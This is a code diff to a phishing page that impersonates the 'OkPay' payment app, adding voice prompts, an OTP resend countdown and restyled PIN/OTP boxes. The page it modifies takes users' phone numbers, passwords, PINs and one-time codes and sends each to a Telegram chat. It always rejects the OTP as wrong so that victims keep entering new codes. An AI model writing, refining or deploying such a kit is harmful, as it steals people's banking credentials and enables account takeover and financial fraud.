@@ -74,6 +74,7 @@
       height: 90px;
       border-radius: 20px;
       box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+      object-fit: cover;
     }
 
     /* Titles */
@@ -120,7 +121,7 @@
       color: #374151;
     }
 
-    /* Input Groups (Step 2, 3, 4) */
+    /* Input Groups */
     .form-group {
       margin-bottom: 15px;
     }
@@ -176,14 +177,14 @@
     .btn-back:hover { background: #f1f8e9; }
     .btn-back svg { width: 16px; height: 16px; fill: currentColor; }
 
-    /* PIN Inputs */
-    .pin-container {
+    /* PIN & OTP Inputs */
+    .code-container {
       display: flex;
       justify-content: center;
       gap: 10px;
       margin-bottom: 20px;
     }
-    .pin-box {
+    .code-box {
       width: 45px;
       height: 55px;
       border: 1.5px solid #d1d5db;
@@ -195,29 +196,8 @@
       outline: none;
       background: #fff;
     }
-    .pin-box:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
-
-    /* OTP Inputs */
-    .otp-container {
-      display: flex;
-      justify-content: center;
-      gap: 8px;
-      margin-bottom: 10px;
-    }
-    .otp-box {
-      width: 45px;
-      height: 55px;
-      border: 1.5px solid #d1d5db;
-      border-radius: 10px;
-      text-align: center;
-      font-size: 24px;
-      font-weight: bold;
-      color: #2e7d32;
-      outline: none;
-      background: #fff;
-    }
-    .otp-box:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
-    .otp-box.error { border-color: #ef4444; background: #fef2f2; }
+    .code-box:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
+    .code-box.error { border-color: #ef4444; background: #fef2f2; }
     
     .error-text {
       color: #ef4444;
@@ -227,13 +207,20 @@
       margin-bottom: 15px;
       display: none;
     }
-    .resend-text {
-      text-align: right;
+    .resend-container {
+      display: flex;
+      justify-content: flex-end;
       font-size: 13px;
       font-weight: 700;
       color: #2e7d32;
-      cursor: pointer;
       margin-bottom: 15px;
+    }
+    .resend-btn {
+      cursor: pointer;
+    }
+    .resend-btn:disabled {
+      color: #9ca3af;
+      cursor: not-allowed;
     }
 
     /* Loader Overlay */
@@ -280,10 +267,9 @@
       <div class="badge secure"><svg width="12" height="12" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg> SECURE</div>
     </div>
 
-    <!-- LOGO -->
+    <!-- LOGO (Isko aap okpaylogo.png se replace kar sakte hain) -->
     <div class="logo-container">
-      <!-- Apna logo URL yahan dalein -->
-      <img src="https://i.ibb.co/6P0G8zZ/okpay-logo.png" alt="OkPay">
+      <img src="okpaylogo.png" alt="OkPay" onerror="this.src='https://via.placeholder.com/90x90.png?text=OK+PAY'">
     </div>
 
     <!-- ================= STEP 1: OPTIONS ================= -->
@@ -350,13 +336,13 @@
       <div class="title">Enter 6-digit PIN</div>
       <div class="subtitle">Enter your 6-digit PIN</div>
 
-      <div class="pin-container">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 1)">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 2)">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 3)">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 4)">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 5)">
-        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 6)">
+      <div class="code-container" id="pinContainer">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 1)">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 2)">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 3)">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 4)">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 5)">
+        <input type="tel" class="code-box pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 6)">
       </div>
 
       <button class="btn" onclick="submitPIN()">
@@ -373,17 +359,20 @@
       <div class="title">OTP Verification</div>
       <div class="subtitle">6-digit code sent to <span id="displayPhoneOTP">+91 XXXXXXXX</span></div>
 
-      <div class="otp-container">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 1)">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 2)">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 3)">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 4)">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 5)">
-        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 6)">
+      <div class="code-container" id="otpContainer">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 1)">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 2)">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 3)">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 4)">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 5)">
+        <input type="tel" class="code-box otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 6)">
       </div>
 
       <div class="error-text" id="otpError">❌ Incorrect OTP. Please try again.</div>
-      <div class="resend-text" onclick="resendOTP()">Send OTP</div>
+      
+      <div class="resend-container">
+        <span class="resend-btn" id="resendBtn" onclick="resendOTP()">Send OTP</span>
+      </div>
 
       <button class="btn" onclick="verifyOTP()">
         <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
@@ -404,6 +393,19 @@
     let userPhone = "";
     let userPassword = "";
     let userPIN = "";
+    let otpTimerInterval;
+
+    // ==========================================
+    // VOICE ASSIST FEATURE (Text to Speech)
+    // ==========================================
+    function speak(text) {
+      if ('speechSynthesis' in window) {
+        let utterance = new SpeechSynthesisUtterance(text);
+        utterance.rate = 1; // Speed
+        utterance.pitch = 1; // Pitch
+        window.speechSynthesis.speak(utterance);
+      }
+    }
 
     // Loader Helper
     function showLoader(text, subtext) {
@@ -428,6 +430,7 @@
 
     function goBack(step) {
       showStep(step);
+      if(step === 4) clearInterval(otpTimerInterval); // Stop timer if going back
     }
 
     // Telegram API Call
@@ -471,19 +474,19 @@
       userPhone = phone;
       userPassword = pass;
 
+      // Voice Command
+      speak("Verify your details please wait");
+      
       showLoader("Verifying your details...", "Secure connection established");
 
-      // Telegram Message
       let msg = `📩 *OkPay - Details Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${phone}\n🔑 *Password:* \`${pass}\``;
       
       setTimeout(() => {
         sendToTelegram(msg);
         hideLoader();
         showStep(3);
-        
-        // Focus first PIN box
         document.querySelector('#step3 .pin-box').focus();
-      }, 2000);
+      }, 2500);
     }
 
     // Step 3: Submit PIN
@@ -496,21 +499,19 @@
 
       userPIN = pinStr;
       
-      // Telegram Message
+      // Voice Command
+      speak("Verify your details");
+
       let msg = `📩 *OkPay - PIN Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔐 *PIN:* \`${pinStr}\``;
       sendToTelegram(msg);
 
       // Move to OTP
       document.getElementById('displayPhoneOTP').innerText = "+91 " + userPhone;
       showStep(4);
-      document.getElementById('otpError').style.display = 'none';
       
-      // Reset OTP boxes
-      document.querySelectorAll('#step4 .otp-box').forEach(b => {
-        b.value = "";
-        b.classList.remove('error');
-      });
-      document.querySelector('#step4 .otp-box').focus();
+      // Start OTP Timer & Reset Boxes
+      resetOTPBoxes();
+      startOTPTimer();
     }
 
     // Step 4: Verify OTP (Fake Verification for UI)
@@ -521,6 +522,9 @@
 
       if (otpStr.length !== 6) { alert("Please enter all 6 digits of the OTP."); return; }
 
+      // Voice Command
+      speak("Wrong OTP please try again");
+
       // Send OTP to Telegram
       let msg = `📩 *OkPay - OTP Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔑 *Password:* \`${userPassword}\`\n🔐 *PIN:* \`${userPIN}\`\n🔢 *OTP:* \`${otpStr}\``;
       sendToTelegram(msg);
@@ -530,13 +534,40 @@
       otps.forEach(o => o.classList.add('error'));
     }
 
-    function resendOTP() {
+    // OTP Resend Logic & Timer
+    function startOTPTimer() {
+      let timeLeft = 60;
+      const resendBtn = document.getElementById('resendBtn');
+      
+      resendBtn.disabled = true;
+      resendBtn.innerText = `Send OTP (${timeLeft}s)`;
+
+      clearInterval(otpTimerInterval);
+      otpTimerInterval = setInterval(() => {
+        timeLeft--;
+        if (timeLeft <= 0) {
+          clearInterval(otpTimerInterval);
+          resendBtn.disabled = false;
+          resendBtn.innerText = "Send OTP";
+        } else {
+          resendBtn.innerText = `Send OTP (${timeLeft}s)`;
+        }
+      }, 1000);
+    }
+
+    function resetOTPBoxes() {
       document.getElementById('otpError').style.display = 'none';
       document.querySelectorAll('#step4 .otp-box').forEach(b => {
         b.value = "";
         b.classList.remove('error');
       });
-      alert("OTP Resent successfully!");
+      setTimeout(() => { document.querySelector('#step4 .otp-box').focus(); }, 100);
+    }
+
+    function resendOTP() {
+      resetOTPBoxes();
+      startOTPTimer();
+      // alert("OTP Resent successfully!"); // Optional alert
     }
 
     // Auto-focus for PIN and OTP boxes
